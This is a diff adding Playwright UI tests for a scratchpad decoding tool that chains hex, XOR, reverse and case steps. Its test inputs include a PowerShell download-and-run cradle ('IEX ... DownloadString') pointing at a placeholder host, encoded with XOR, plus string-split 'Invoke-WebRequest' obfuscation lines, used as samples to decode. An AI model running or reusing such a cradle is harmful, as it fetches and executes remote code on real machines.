@@ -101,18 +101,19 @@ async function addStep(page: Page, query: string): Promise<void> {
   await settle(page);
 }
 
-// A scratchpad with a 30-line input and `n` Reverse steps after it, each
-// card marked (`__k`, its position now) so that a test can tell whether
-// it is still the same element later.
-async function recipeOf(page: Page, n: number): Promise<void> {
+// A scratchpad with an input of `lines` lines (3: cards short enough
+// for one to be wholly in the column wherever it is scrolled) and `n`
+// Reverse steps after it, each card marked (`__k`, its position now) so
+// that a test can tell whether it is still the same element later.
+async function recipeOf(page: Page, n: number, lines = 3): Promise<void> {
   await openScratchpad(page);
-  await page.evaluate((n) => {
+  await page.evaluate(({ n, lines }) => {
     const app = (window as any).app;
     const s = app._scratchCurrent;
-    const lines = Array.from({ length: 30 }, (_, i) => `$v${i} = 'Inv' + 'oke' + '-Web' + 'Req' + 'uest' # line ${i}`);
-    app._scratchSetInput(s, { text: lines.join('\n') });
+    const text = Array.from({ length: lines }, (_, i) => `$v${i} = 'Inv' + 'oke' + '-Web' + 'Req' + 'uest' # line ${i}`);
+    app._scratchSetInput(s, { text: text.join('\n') });
     for (let i = 0; i < n; i++) app._scratchAddStep(s, 'reverse', {}, { index: s.recipe.steps.length });
-  }, n);
+  }, { n, lines });
   await settle(page);
   await page.evaluate(() => {
     document.querySelectorAll('#scratch-root .sp-step').forEach((el, k) => { (el as any).__k = k; });
@@ -333,6 +334,246 @@ test.describe('scratchpad', () => {
       const ta = document.activeElement as HTMLTextAreaElement;
       return [ta.selectionStart, ta.selectionEnd];
     })).toEqual([3, 10]);
+  });
+
+  // ── Outputs: height, the foot, stale results, "needs" ────────────────
+
+  test('a box fits its text up to 16 lines: 61 lines typed into the input, and a 200 KB line, are at the cap', async ({ page }) => {
+    await openScratchpad(page);
+    const ta = page.locator('#scratch-root .sp-input-card .sp-out textarea');
+    // Height of `lines` lines of this box, by its own computed style.
+    const px = (lines: number) => ta.evaluate((el, lines) => {
+      const cs = getComputedStyle(el);
+      const n = (k: string) => parseFloat((cs as any)[k]) || 0;
+      return lines * n('lineHeight') + n('paddingTop') + n('paddingBottom') + n('borderTopWidth') + n('borderBottomWidth');
+    }, lines);
+    const height = () => ta.evaluate(el => el.getBoundingClientRect().height);
+    // Empty, it has room to paste into.
+    expect(Math.abs(await height() - await px(5))).toBeLessThan(1);
+    const script = Array.from({ length: 61 }, (_, i) => `$v${i} = 'Inv' + 'oke' + '-Web' + 'Req' + 'uest' # line ${i}`).join('\n');
+    await ta.focus();
+    await page.keyboard.insertText(script);
+    await settle(page);
+    expect(await ta.inputValue()).toBe(script);
+    expect(Math.abs(await height() - await px(16))).toBeLessThan(1);
+    // Six lines: six lines high.
+    await ta.fill(script.split('\n').slice(0, 6).join('\n'));
+    await settle(page);
+    expect(Math.abs(await height() - await px(6))).toBeLessThan(1);
+    // One line of 200 KB.
+    await ta.fill('A'.repeat(200 * 1024));
+    await settle(page);
+    expect(Math.abs(await height() - await px(16))).toBeLessThan(1);
+    // A step's output follows the same rule.
+    await addStep(page, 'reverse');
+    const out = page.locator('#scratch-root .sp-step').nth(0).locator('.sp-out textarea');
+    expect(Math.abs(await out.evaluate(el => el.getBoundingClientRect().height) - await px(16))).toBeLessThan(1);
+  });
+
+  test('clicking into another card moves no card', async ({ page }) => {
+    await recipeOf(page, 4, 30);
+    await page.evaluate(() => { document.querySelector('#scratch-root .sp-main')!.scrollTop = 0; });
+    const tops = () => page.evaluate(() => Array.from(document.querySelectorAll('#scratch-root .sp-card'))
+      .map(c => Math.round(c.getBoundingClientRect().top)));
+    const before = await tops();
+    // Step 1 is not the current card: press in its output.
+    expect(await page.locator('#scratch-root .sp-step').nth(0).evaluate(el => el.classList.contains('is-current'))).toBe(false);
+    const box = (await page.locator('#scratch-root .sp-step').nth(0).locator('.sp-out textarea').boundingBox())!;
+    await page.mouse.move(box.x + 100, box.y + 20);
+    await page.mouse.down();
+    expect(await tops()).toEqual(before);
+    await page.mouse.up();
+    await settle(page);
+    expect(await page.locator('#scratch-root .sp-step').nth(0).evaluate(el => el.classList.contains('is-current'))).toBe(true);
+    expect(await tops()).toEqual(before);
+    // And back to the input card.
+    await page.locator('#scratch-root .sp-input-card .sp-card-head').click();
+    await settle(page);
+    expect(await tops()).toEqual(before);
+  });
+
+  test('a selection: its actions are in the foot under the text, which does not move; the foot sticks while it is there', async ({ page }) => {
+    await recipeOf(page, 3, 30);
+    const card = page.locator('#scratch-root .sp-step').nth(1);
+    const ta = card.locator('.sp-out textarea');
+    // The card's top a little above the bottom of the column: its foot is
+    // below the column's edge.
+    await page.evaluate(() => {
+      const main = document.querySelector('#scratch-root .sp-main')!;
+      const c = document.querySelectorAll('#scratch-root .sp-step')[1];
+      main.scrollTop += c.getBoundingClientRect().top - (main.getBoundingClientRect().bottom - 200);
+    });
+    const at = () => ta.evaluate(el => Math.round(el.getBoundingClientRect().top));
+    const foot = () => card.locator('.sp-out-bar').evaluate((el) => {
+      const m = document.querySelector('#scratch-root .sp-main')!.getBoundingClientRect();
+      return { bottom: Math.round(el.getBoundingClientRect().bottom), mBottom: Math.round(m.bottom) };
+    });
+    const top0 = await at();
+    const f0 = await foot();
+    expect(f0.bottom).toBeGreaterThan(f0.mBottom);
+    await ta.evaluate((el: HTMLTextAreaElement) => { el.focus({ preventScroll: true }); el.setSelectionRange(5, 40); el.dispatchEvent(new Event('select')); });
+    const bar = card.locator('.sp-out-bar .sp-selbar');
+    await expect(bar).toBeVisible();
+    await expect(bar).toContainText('35 chars');
+    expect(await at()).toBe(top0);
+    // The foot is on screen, at the column's bottom edge.
+    const f1 = await foot();
+    expect(f1.bottom).toBeLessThanOrEqual(f1.mBottom);
+    await expect(card.locator('.sp-step-status')).toBeHidden();
+    // The selection collapses (no event of the page's own): the actions go.
+    await ta.evaluate((el: HTMLTextAreaElement) => el.setSelectionRange(7, 7));
+    await expect(bar).toBeHidden();
+    await expect(card.locator('.sp-step-status')).toBeVisible();
+    expect(await at()).toBe(top0);
+    expect((await foot()).bottom).toBe(f0.bottom);
+    // Selected again, then focus goes to another card: they go.
+    await ta.evaluate((el: HTMLTextAreaElement) => { el.focus({ preventScroll: true }); el.setSelectionRange(5, 40); el.dispatchEvent(new Event('select')); });
+    await expect(bar).toBeVisible();
+    await page.locator('#scratch-root .sp-step').nth(0).focus();
+    await expect(page.locator('#scratch-root .sp-selbar')).toBeHidden();
+    // "Decode with…" keeps them while its picker is open; Esc gives the
+    // selection back with them.
+    await ta.evaluate((el: HTMLTextAreaElement) => { el.focus({ preventScroll: true }); el.setSelectionRange(5, 40); el.dispatchEvent(new Event('select')); });
+    await bar.locator('button', { hasText: 'Decode with' }).click();
+    await expect(page.locator('#scratch-root .sp-picker-search')).toBeFocused();
+    await expect(bar).toBeVisible();
+    await page.keyboard.press('Escape');
+    await settle(page);
+    await expect(ta).toBeFocused();
+    await expect(bar).toBeVisible();
+    expect(await ta.evaluate((el: HTMLTextAreaElement) => [el.selectionStart, el.selectionEnd])).toEqual([5, 40]);
+  });
+
+  test('XOR with no key needs one: no red, nothing failed, the field marked; a bad key is a failure', async ({ page }) => {
+    await openScratchpad(page);
+    const secret = "IEX (New-Object Net.WebClient).DownloadString('http://paste.example.invalid/a.ps1')";
+    await page.locator('#scratch-root .sp-input-card textarea').fill(Buffer.from(secret).map(b => b ^ 0x4a).toString('hex'));
+    await settle(page);
+    await addStep(page, 'from hex');
+    await addStep(page, 'xor');
+    await addStep(page, 'reverse');
+    const xor = page.locator('#scratch-root .sp-step').nth(1);
+    const key = xor.locator('.sp-param-text input');
+    await expect(xor).not.toHaveClass(/is-error/);
+    await expect(xor.locator('.sp-step-status')).toHaveText('Needs a key.');
+    await expect(key).toHaveClass(/is-needed/);
+    await expect(page.locator('#scratch-root .sp-status-line')).not.toContainText('failed');
+    await expect(page.locator('#scratch-root .sp-step').nth(2).locator('.sp-step-status')).toContainText('Waiting for step 2');
+    // A key that is not hex: that is a failure.
+    await key.fill('zz');
+    await settle(page);
+    await expect(xor).toHaveClass(/is-error/);
+    await expect(key).not.toHaveClass(/is-needed/);
+    await expect(page.locator('#scratch-root .sp-status-line')).toContainText('1 failed');
+    await key.fill('4a');
+    await settle(page);
+    await expect(xor).not.toHaveClass(/is-error/);
+    expect(await stepText(page, 2)).toBe(secret);
+    await expect(page.locator('#scratch-root .sp-status-line')).not.toContainText('failed');
+  });
+
+  test('a step in error: the cards after it keep their heights and their last text, read-only', async ({ page }) => {
+    await openScratchpad(page);
+    const secret = "IEX (New-Object Net.WebClient).DownloadString('http://paste.example.invalid/a.ps1')\n".repeat(4);
+    await page.locator('#scratch-root .sp-input-card textarea').fill(Buffer.from(secret).map(b => b ^ 0x4a).toString('hex'));
+    await settle(page);
+    await addStep(page, 'from hex');
+    await addStep(page, 'xor');
+    await page.locator('#scratch-root .sp-step').nth(1).locator('.sp-param-text input').fill('4a');
+    await settle(page);
+    await addStep(page, 'reverse');
+    await addStep(page, 'case');
+    const state = () => page.evaluate(() => Array.from(document.querySelectorAll('#scratch-root .sp-step')).map(c => {
+      const ta = c.querySelector('.sp-out textarea') as HTMLTextAreaElement | null;
+      const r = c.getBoundingClientRect();
+      return {
+        height: Math.round(r.height), top: Math.round(r.top),
+        text: ta ? ta.value : null, readOnly: ta ? ta.readOnly : null,
+        stale: c.classList.contains('is-stale'),
+        copy: (c.querySelector('.sp-out-bar .sp-btn') as HTMLButtonElement).disabled,
+      };
+    }));
+    await page.evaluate(() => { document.querySelector('#scratch-root .sp-main')!.scrollTop = 0; });
+    const ok = await state();
+    expect(ok.map(c => c.stale)).toEqual([false, false, false, false]);
+    expect(ok[3].text).toBe(secret.split('').reverse().join('').toLowerCase());
+    // Step 2 fails. (The key is typed without scrolling the column.)
+    const key = (v: string) => page.locator('#scratch-root .sp-step').nth(1).locator('.sp-param-text input').evaluate((el: HTMLInputElement, v) => {
+      el.value = v;
+      el.dispatchEvent(new Event('input', { bubbles: true }));
+    }, v);
+    await key('4g');
+    await settle(page);
+    const bad = await state();
+    await expect(page.locator('#scratch-root .sp-step').nth(1)).toHaveClass(/is-error/);
+    for (const k of [2, 3]) {
+      expect(bad[k].height).toBe(ok[k].height);
+      expect(bad[k].text).toBe(ok[k].text);
+      expect(bad[k].readOnly).toBe(true);
+      expect(bad[k].stale).toBe(true);
+      expect(bad[k].copy).toBe(true);
+    }
+    // Step 2's own output stays where it was, stale.
+    expect(bad[1].text).toBe(ok[1].text);
+    expect(bad[1].stale).toBe(true);
+    expect(bad.slice(0, 2).map(c => c.top)).toEqual(ok.slice(0, 2).map(c => c.top));
+    // No selection actions on a stale output.
+    await page.locator('#scratch-root .sp-step').nth(2).locator('.sp-out textarea').evaluate((el: HTMLTextAreaElement) => {
+      el.focus({ preventScroll: true }); el.setSelectionRange(1, 9); el.dispatchEvent(new Event('select'));
+    });
+    await expect(page.locator('#scratch-root .sp-selbar')).toBeHidden();
+    await page.locator('#scratch-root .sp-step').nth(2).focus();
+    // Fixed: the results come back in place, editable.
+    await key('4a');
+    await settle(page);
+    const back = await state();
+    const noTop = (cs: any[]) => cs.map(({ top, ...c }) => c);
+    expect(noTop(back)).toEqual(noTop(ok));
+  });
+
+  test('expand: the box fills the column, and stays so when a step is added elsewhere; again, back to the cap', async ({ page }) => {
+    await recipeOf(page, 3, 30);
+    const card = page.locator('#scratch-root .sp-step').nth(1);
+    const ta = card.locator('.sp-out textarea');
+    const capH = await ta.evaluate(el => el.getBoundingClientRect().height);
+    await card.locator('.sp-expand').click();
+    const fill = () => card.evaluate((el) => {
+      const m = document.querySelector('#scratch-root .sp-main') as HTMLElement;
+      const mr = m.getBoundingClientRect(), r = el.getBoundingClientRect();
+      return { h: r.height, room: m.clientHeight, inside: r.top >= mr.top && r.bottom <= mr.bottom,
+        box: (el.querySelector('.sp-out textarea') as HTMLElement).getBoundingClientRect().height };
+    });
+    const f = await fill();
+    expect(f.inside).toBe(true);
+    expect(f.h).toBeGreaterThan(f.room - 30);
+    expect(f.h).toBeLessThanOrEqual(f.room);
+    expect(f.box).toBeGreaterThan(capH);
+    await expect(card.locator('.sp-expand')).toHaveAttribute('aria-pressed', 'true');
+    // A step added after step 1: the expanded card is the same, and as tall.
+    await page.locator('#scratch-root .sp-step').nth(0).focus();
+    await addStep(page, 'case');
+    expect(await cardMarks(page)).toEqual([0, -1, 1, 2]);
+    const moved = page.locator('#scratch-root .sp-step').nth(2);
+    expect(Math.round(await moved.locator('.sp-out textarea').evaluate(el => el.getBoundingClientRect().height))).toBe(Math.round(f.box));
+    await expect(moved.locator('.sp-expand')).toHaveAttribute('aria-pressed', 'true');
+    // Its text changed (the new step is before it): still expanded.
+    expect(await stepText(page, 3)).not.toBe('');
+    await moved.locator('.sp-expand').click();
+    expect(Math.round(await moved.locator('.sp-out textarea').evaluate(el => el.getBoundingClientRect().height))).toBe(Math.round(capH));
+    await expect(moved.locator('.sp-expand')).toHaveAttribute('aria-pressed', 'false');
+  });
+
+  test('a step\'s time is shown from 100 ms', async ({ page }) => {
+    await recipeOf(page, 1);
+    const status = page.locator('#scratch-root .sp-step').nth(0).locator('.sp-step-status');
+    await expect(status).toContainText('3 lines');
+    await expect(status).not.toContainText(/\d ms/);
+    await page.evaluate(() => {
+      const app = (window as any).app, s = app._scratchCurrent;
+      s.results[0] = Object.assign({}, s.results[0], { ms: 1234 });
+      app._scratchPaintResult(s, 0);
+    });
+    await expect(status).toContainText('1,234 ms');
   });
 
   test('paste, add steps, see each output and the indicators beside it', async ({ page }) => {
